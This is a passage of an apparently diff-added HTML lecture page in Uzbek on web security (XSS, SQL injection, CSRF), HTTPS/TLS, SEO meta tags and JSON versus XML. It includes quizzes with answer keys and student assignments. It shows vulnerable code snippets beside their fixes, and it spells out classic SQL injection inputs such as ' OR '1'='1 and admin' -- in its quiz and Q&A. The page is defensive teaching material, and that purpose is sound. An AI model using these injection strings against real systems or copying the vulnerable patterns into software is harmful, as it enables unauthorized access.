+  [["sitemap.xml","XML"],["REST API javobi (Uzum mahsulotlari)","JSON"],["package.json — loyiha sozlamalari","JSON"],["RSS yangiliklar lentasi","XML"],["SVG vektor rasm","XML"],["JSON.parse()","JSON matnni JS obyektiga aylantiradi"],["DOMParser","XML matnni DOM daraxtiga aylantiradi"]]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Ko‘p uchraydigan xatolar" data-sub="Ogohlantirish">
+  <h2>Ko‘p uchraydigan xatolar</h2>
+  <div class="table-wrap"><table><thead><tr><th>Xato</th><th>Oqibati</th><th>To‘g‘risi</th></tr></thead><tbody>
+    <tr><td><code>echo $_GET['q'];</code></td><td>Aks etuvchi XSS</td><td><code>echo htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8');</code></td></tr>
+    <tr><td><code>el.innerHTML = foydalanuvchiMatni;</code></td><td>DOM-based XSS</td><td><code>el.textContent = foydalanuvchiMatni;</code></td></tr>
+    <tr><td><code>"… WHERE id = $id"</code></td><td>SQL injection (qo‘shtirnoqsiz ham!)</td><td><code>prepare('… WHERE id = ?')</code> + <code>execute([$id])</code></td></tr>
+    <tr><td><code>&lt;a href="delete.php?id=5"&gt;</code></td><td>CSRF: begona sahifadagi <code>&lt;img src&gt;</code> ham o‘chirib yuboradi</td><td>O‘chirish — POST + CSRF token</td></tr>
+    <tr><td>Sertifikat muddati o‘tib ketdi</td><td>Brauzer katta qizil ogohlantirish chiqaradi, mijozlar ketadi</td><td>certbot avtomatik yangilanishi + monitoring</td></tr>
+    <tr><td>Barcha sahifalarda bir xil <code>&lt;title&gt;</code> va description</td><td>Qidiruv natijasida sahifalar farqlanmaydi</td><td>Har sahifaga noyob title/description</td></tr>
+    <tr><td><code>{'ism': 'Ali',}</code></td><td><code>JSON.parse</code> → SyntaxError</td><td><code>{"ism": "Ali"}</code> — qo‘sh qo‘shtirnoq, oxirgi vergulsiz</td></tr>
+    <tr><td>Maxfiy panelni faqat <code>robots.txt</code> bilan «yashirish»</td><td>Manzil hammaga ma’lum bo‘ladi</td><td>Autentifikatsiya va ruxsat nazorati</td></tr>
+  </tbody></table></div>
+</section>
+
+<section class="sec" data-toc="Mustahkamlash" data-sub="Mashqlar">
+  <h2>Mustahkamlash</h2>
+  <div class="minut"><h4>// 1 DAQIQADA ESLAB QOLING</h4><ol>
+    <li><b>XSS</b> → chiqarishda qochiring: PHP’da <code>htmlspecialchars()</code>, JS’da <code>textContent</code>; qo‘shimcha: CSP, HttpOnly.</li>
+    <li><b>SQL injection</b> → faqat prepared statement (<code>?</code> yoki <code>:nom</code>), hech qachon satr yopishtirish emas.</li>
+    <li><b>CSRF</b> → CSRF token + <code>SameSite</code> cookie; holat o‘zgartiruvchi amallar faqat POST.</li>
+    <li><b>HTTPS</b> = HTTP + TLS: maxfiylik, yaxlitlik, haqiqiylik; sertifikat CA zanjiri bilan tekshiriladi; HSTS HTTPS’ni majburlaydi.</li>
+    <li><b>SEO</b>: noyob title (~60) va description (~160), canonical, og:*, sitemap.xml + robots.txt.</li>
+    <li><b>JSON</b> — API’lar tili (<code>JSON.parse</code>/<code>json_encode</code>), <b>XML</b> — sitemap, RSS, SVG (<code>DOMParser</code>/<code>simplexml</code>).</li>
+  </ol></div>
+  <div class="hayot">
+    <div><span class="e">🏦</span><b>Internet-banking</b>HTTPS + HSTS, CSRF token, SMS-kod — bir nechta himoya qatlami birgalikda.</div>
+    <div><span class="e">✈️</span><b>Telegram havolasi</b>Do‘stingizga sayt havolasini tashlaganingizda chiqadigan rasm va sarlavha — og:image va og:title.</div>
+    <div><span class="e">🛒</span><b>Uzum Market</b>«Savatga qo‘shish» — AJAX so‘rov, javob JSON, sahifa yangilanmaydi.</div>
+  </div>
+  <div class="w-tf" data-title="To‘g‘rimi yoki noto‘g‘rimi?"><script type="application/json">
+  [{"s":"Prepared statement’da foydalanuvchi ma’lumoti SQL kodi sifatida talqin qilinmaydi.","a":true,"e":"Shablon va qiymat alohida yuboriladi; qiymat faqat ma’lumot sifatida joylanadi."},
+   {"s":"<code>htmlspecialchars()</code> SQL injection’dan ham himoya qiladi.","a":false,"e":"U HTML kontekst uchun. SQL uchun — prepared statements. Har bir kontekstning o‘z himoyasi bor."},
+   {"s":"CSRF hujumida hujumchi qurbonning cookie’sini o‘g‘irlaydi.","a":false,"e":"Yo‘q — u cookie’ni ko‘rmaydi ham. Brauzerning o‘zi cookie’ni so‘rovga qo‘shib yuboradi; hujumchi shundan foydalanadi."},
+   {"s":"JSON’da kalitlar bitta qo‘shtirnoqda yozilishi mumkin.","a":false,"e":"Faqat qo‘sh qo‘shtirnoq: <code>\"kalit\"</code>."},
+   {"s":"Bitta sitemap faylida 50 000 tadan ortiq URL bo‘lmasligi kerak.","a":true,"e":"Ko‘proq bo‘lsa, bir nechta xarita va sitemap index ishlatiladi."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Yakuniy test" data-sub="Nazorat">
+  <h2>Yakuniy test</h2>
+  <div class="w-quiz" data-title="15-ma’ruza bo‘yicha yakuniy test"><script type="application/json">
+  [{"q":"Blog izohida yozilgan <code>&lt;script&gt;</code> barcha mehmonlar brauzerida bajarilyapti. Bu qaysi zaiflik?","o":["Saqlanadigan (stored) XSS","SQL injection","CSRF","Aks etuvchi XSS"],"a":0,"e":"Zararli kod bazada saqlanib, har bir ko‘ruvchiga yetkazilyapti — stored XSS."},
+   {"q":"PHP’da foydalanuvchi matnini HTML’ga xavfsiz chiqaruvchi funksiya qaysi?","o":["htmlspecialchars()","addslashes()","strip_tags() faqat","json_encode()"],"a":0,"e":"htmlspecialchars() & &lt; &gt; \" ' belgilarini mohiyatlarga aylantiradi."},
+   {"q":"<code>login='admin' -- ' AND parol='…'</code> so‘rovida <code>--</code> nima qiladi?","o":["Qolgan qismni izohga aylantirib, parol shartini o‘chiradi","Parolni shifrlaydi","Xato chiqaradi","Ikki shartni birlashtiradi"],"a":0,"e":"SQL’da -- dan keyingi matn izoh hisoblanadi."},
+   {"q":"SQL injection’ga qarshi asosiy himoya qaysi?","o":["Prepared statements (parametrlangan so‘rovlar)","HTTPS","robots.txt","Qo‘shtirnoqlarni JavaScript’da olib tashlash"],"a":0,"e":"So‘rov tuzilmasi va ma’lumot alohida yuboriladi."},
+   {"q":"CSRF hujumi nima sababdan ishlaydi?","o":["Brauzer saytga so‘rovga uning cookie’larini avtomatik qo‘shgani uchun","Parol kuchsiz bo‘lgani uchun","HTTPS yo‘qligi uchun","JSON ishlatilgani uchun"],"a":0,"e":"Begona sayt yuborgan so‘rov ham qurbonning sessiya cookie’si bilan boradi."},
+   {"q":"TLS 1.3 da sessiya kaliti qanday paydo bo‘ladi?","o":["Ikki tomon Diffie–Hellman (ECDHE) yordamida alohida hisoblaydi","Server uni ochiq matnda yuboradi","Sertifikat ichida yozilgan","Brauzer CA’dan so‘rab oladi"],"a":0,"e":"Kalit ulushlari almashinadi, umumiy kalit esa uzatilmaydi."},
+   {"q":"<code>Strict-Transport-Security</code> sarlavhasi nima qiladi?","o":["Brauzerni saytga faqat HTTPS orqali kirishga majbur qiladi","Sertifikat beradi","Cookie’ni HttpOnly qiladi","Saytni indeksatsiyadan olib tashlaydi"],"a":0,"e":"HSTS — max-age davomida faqat HTTPS."},
+   {"q":"Telegram’da havola kartasidagi rasm qaysi teg bilan beriladi?","o":["&lt;meta property=\"og:image\"&gt;","&lt;meta name=\"keywords\"&gt;","&lt;link rel=\"icon\"&gt;","&lt;img alt&gt;"],"a":0,"e":"Open Graph protokolining og:image xususiyati."},
+   {"q":"<code>link rel=\"canonical\"</code> nima uchun kerak?","o":["Bir xil kontentli bir nechta URL ichidan asosiysini ko‘rsatish uchun","Sahifani tezlashtirish uchun","Sertifikatni ulash uchun","CSS ulash uchun"],"a":0,"e":"Takroriy URL’lar (masalan, ?utm=…) reytingni bo‘lib yubormaydi."},
+   {"q":"Qaysi JSON matni to‘g‘ri?","o":["{\"ism\": \"Ali\", \"yosh\": 20}","{'ism': 'Ali'}","{ism: \"Ali\"}","{\"ism\": \"Ali\",}"],"a":0,"e":"Kalit va satrlar qo‘sh qo‘shtirnoqda, oxirgi vergul yo‘q."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Nazorat savollari" data-sub="Savol-javob">
+  <h2>Nazorat savollari</h2>
+  <div class="qa-list">
+    <details class="qa"><summary>OWASP Top 10 nima va unda in’yeksiyalar qaysi o‘rinda?</summary><p>Veb-ilovalardagi eng xavfli zaiflik toifalari ro‘yxati. 2021-yil tahririda Injection (SQL injection, XSS va boshqalar) A03 o‘rinda, birinchi o‘rinda Broken Access Control.</p></details>
+    <details class="qa"><summary>XSS’ning uch turini ayting va farqini tushuntiring.</summary><p>Stored — kod bazada saqlanadi va hammaga ko‘rsatiladi; reflected — kod so‘rovda (URL) keladi va javobda aks etadi; DOM-based — mijoz JS’i xavfli qiymatni innerHTML kabi joyga yozadi.</p></details>
+    <details class="qa"><summary>htmlspecialchars() qaysi belgilarni almashtiradi va nega &amp; birinchi?</summary><p>&amp; &lt; &gt; " ' (ENT_QUOTES bilan). &amp; birinchi almashtiriladi, aks holda boshqa almashtirishlar natijasidagi &amp; belgisi qayta qochirilib, &amp;amp;lt; kabi buzuq matn chiqadi.</p></details>
+    <details class="qa"><summary>SQL injection qanday ishlaydi? Misol keltiring.</summary><p>Foydalanuvchi matni SQL satriga yopishtiriladi va qo‘shtirnoq orqali satrdan chiqib, so‘rov mantiqini o‘zgartiradi: <code>' OR '1'='1</code> sharti har doim rost bo‘ladi, <code>admin' -- </code> parol shartini izohga aylantiradi.</p></details>
+    <details class="qa"><summary>Prepared statement nima uchun SQL injection’dan himoya qiladi?</summary><p>So‘rov shabloni avval tahlil qilinadi, parametrlar keyin alohida faqat ma’lumot sifatida beriladi — ular so‘rov tuzilmasini o‘zgartira olmaydi.</p></details>
+    <details class="qa"><summary>CSRF hujumi va unga qarshi ikki himoya usuli.</summary><p>Begona sayt qurbon brauzeri orqali uning cookie’si bilan so‘rov yuboradi. Himoya: har formada sessiyaga bog‘langan CSRF token; cookie’ga SameSite=Lax/Strict; holat o‘zgartiruvchi amallar faqat POST.</p></details>
+    <details class="qa"><summary>HTTPS qanday uch xavfsizlik xususiyatini beradi?</summary><p>Maxfiylik (shifrlash), yaxlitlik (o‘zgartirishni aniqlash), haqiqiylik (sertifikat bilan server shaxsini tasdiqlash).</p></details>
+    <details class="qa"><summary>Sertifikat zanjiri qanday tekshiriladi? Let’s Encrypt’ning o‘ziga xosligi nimada?</summary><p>Sayt sertifikati oraliq CA tomonidan, oraliq CA ildiz CA tomonidan imzolangan; ildiz sertifikat brauzer/OS ishonch omborida bo‘lishi kerak, domen nomi va muddat ham tekshiriladi. Let’s Encrypt — bepul, avtomatik (ACME), 90 kunlik sertifikatlar.</p></details>
+    <details class="qa"><summary>title, meta description, canonical va og:image teglarining vazifasi.</summary><p>title — tab va natijadagi sarlavha; description — natija ostidagi tavsif; canonical — sahifaning asosiy URL’i; og:image — ijtimoiy tarmoq va messenjerdagi havola kartasining rasmi.</p></details>
+    <details class="qa"><summary>XML va JSON’ni 4 mezon bo‘yicha taqqoslang. AJAX’da qaysi biri ko‘proq ishlatiladi?</summary><p>Tuzilish (teglar/atributlar vs obyekt/massiv), turlar (hammasi matn vs son, bool, null), hajm (XML kattaroq), JS’da o‘qish (DOMParser vs JSON.parse). Bugun AJAX va REST API’larda asosan JSON.</p></details>
+  </div>
+</section>
+
+<section class="sec" data-toc="Mustaqil ish" data-sub="Topshiriq">
+  <h2>Mustaqil ish</h2>
+  <p>Fan dasturidagi mustaqil ta’lim mavzulari: <b>«HTTPS va SSL/TLS sertifikatlarning ishlash mexanizmini tahlil qilish.»</b>, <b>«Qidiruv tizimlari uchun optimallashtirish (SEO) ning asosiy omillarini o‘rganish.»</b> va <b>«XML va JSON formatlarini taqqoslash, ularning veb xizmatlardagi o‘rnini o‘rganish.»</b> (har biri 6 soat).</p>
+  <ol class="num-list">
+    <li><b>HTTPS tahlili.</b> O‘zingiz tanlagan 3 ta o‘zbek saytining (masalan, universitet, bank, davlat xizmati) sertifikatini brauzerda oching: kimga berilgan, CA zanjiri, amal qilish muddati, kalit algoritmi. Jadval tuzing va TLS 1.3 qo‘l siqishini o‘z so‘zingiz bilan sxemada chizing.</li>
+    <li><b>SEO auditi.</b> Variantingizdagi sayt sahifasi uchun to‘liq <code>&lt;head&gt;</code> (title, description, viewport, canonical, og:*), sitemap.xml (kamida 6 URL) va robots.txt yozing. Brauzer «Sahifa kodini ko‘rish» orqali 2 ta mashhur saytning meta teglarini tahlil qiling.</li>
+    <li><b>XML va JSON.</b> Variantingizdagi ma’lumotni (kamida 5 yozuv) ikkala formatda yozing, hajmini (baytlarda) solishtiring va JS’da ikkalasini ham o‘qib, sahifaga jadval qilib chiqaring (bu darsdagi Mashq 3–4 namunasida).</li>
+  </ol>
+  <div class="w-variant" data-title="Individual topshiriq"><script type="application/json">
+  ["Universitet kutubxonasi sayti: kitoblar katalogi (nom, muallif, yil, mavjudligi).","Onlayn kurs platformasi: kurslar (nom, o‘qituvchi, davomiyligi, narxi).","Andijondagi kafe: menyu (taom, toifa, narx, mavjudligi).","Avtosalon: avtomobillar (model, yil, narx, rangi).","Shahar sport klubi: mashg‘ulotlar jadvali (sport turi, murabbiy, kun, vaqt).","Kinoteatr: seanslar (film, zal, vaqt, chipta narxi).","Talabalar turar joyi: xonalar (raqam, qavat, o‘rinlar soni, bo‘sh o‘rin).","Kitob do‘koni: yangi kitoblar (nom, janr, narx, sahifalar soni).","Mobil operator: tariflar (nom, internet GB, daqiqalar, oylik to‘lov).","Turistik agentlik: sayohatlar (shahar, kunlar soni, narx, mehmonxona yulduzi).","Dorixona: dorilar (nom, ishlab chiqaruvchi, narx, retseptlimi).","Fermer bozori onlayn do‘koni: mahsulotlar (nom, kg narxi, hudud, mavjud miqdor)."]
+  </script></div>
+  <div class="table-wrap"><div class="cap">Baholash mezonlari (individual topshiriq)</div>
+  <table><thead><tr><th>Mezon</th><th>Ball</th></tr></thead><tbody>
+    <tr><td>Sertifikatlar jadvali va TLS qo‘l siqishi sxemasi to‘g‘ri, atamalar o‘rinli</td><td>1</td></tr>
+    <tr><td>&lt;head&gt; meta teglari to‘liq va talablarga mos (uzunliklar, canonical, og:*)</td><td>1</td></tr>
+    <tr><td>sitemap.xml va robots.txt sintaktik to‘g‘ri, noindex sahifalar chiqarilgan</td><td>1</td></tr>
+    <tr><td>XML va JSON variantlari to‘g‘ri, hajmlar solishtirilgan, JS’da ikkalasi o‘qiladi</td><td>1</td></tr>
+    <tr><td>Xulosa: qaysi holatda qaysi format va qanday SEO chorasi afzal — asoslangan</td><td>1</td></tr>
+  </tbody></table></div>
+</section>
+
+<section class="sec" data-toc="Xulosa" data-sub="Yakun">
+  <h2>Xulosa</h2>
+  <div class="takeaways">
+    <div><b>Kiritishni tekshir, chiqarishni qochir</b>Foydalanuvchidan kelgan har qanday ma’lumot — ishonchsiz.</div>
+    <div><b>XSS</b>htmlspecialchars(ENT_QUOTES) va textContent; qo‘shimcha — CSP va HttpOnly cookie.</div>
+    <div><b>SQL injection</b>Faqat prepared statement: shablon alohida, ma’lumot alohida.</div>
+    <div><b>CSRF</b>CSRF token + SameSite cookie; o‘zgartirish amallari faqat POST.</div>
+    <div><b>HTTPS / TLS</b>Maxfiylik, yaxlitlik, haqiqiylik; sertifikat CA zanjiri; Let’s Encrypt — 90 kun, avtomatik; HSTS.</div>
+    <div><b>Meta teglar</b>Noyob title va description, viewport, canonical, Open Graph kartasi.</div>
+    <div><b>sitemap.xml + robots.txt</b>Robotga xarita va yo‘l-yo‘riq; robots.txt — himoya emas.</div>
+    <div><b>JSON va XML</b>JSON — API va AJAX tili (JSON.parse/json_encode), XML — sitemap, RSS, SVG (DOMParser/simplexml).</div>
+  </div>
+</section>
